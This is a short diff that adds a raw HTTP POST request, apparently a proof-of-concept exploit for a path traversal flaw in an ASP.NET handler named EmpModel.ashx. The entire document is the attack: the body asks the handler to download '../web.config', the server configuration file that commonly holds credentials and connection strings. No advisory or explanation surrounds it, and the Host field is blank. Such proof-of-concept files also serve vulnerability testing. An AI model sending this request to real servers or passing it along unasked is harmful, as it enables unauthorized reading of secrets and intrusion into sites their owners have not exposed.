@@ -1,0 +1,5 @@
+POST /ashx/EmpModel.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+downloadfile=1&filename=../web.config
